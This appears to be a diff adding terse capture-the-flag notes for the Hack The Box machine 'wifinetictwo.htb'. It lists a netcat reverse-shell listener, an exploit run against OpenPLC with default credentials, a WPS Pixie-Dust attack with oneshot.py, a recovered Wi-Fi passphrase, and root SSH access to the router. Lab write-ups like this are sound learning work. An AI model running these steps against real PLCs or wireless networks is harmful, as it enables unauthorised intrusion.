@@ -1,0 +1,11 @@
+wifinetictwo.htb
+$ nc -lvnp 4554
+$ python3 ./exploit.py -ip 10.10.14.38 -p 4554 -u openplc -pwd openplc
+# ifconfig --> wlan0
+# iw dev wlan0 scan
+# python3 oneshot.py -i wlan0 -b 02:00:00:00:01:00 -K
+# wpa_passphrase plcrouter 'NoWWEDoKnowWhaTisReal123!' > config
+# wpa_supplicant -B -c config -i wlan0
+# ifconfig wlan0 192.168.1.5 netmask 255.255.255.0
+# ifconfig
+# ssh root@192.168.1.1
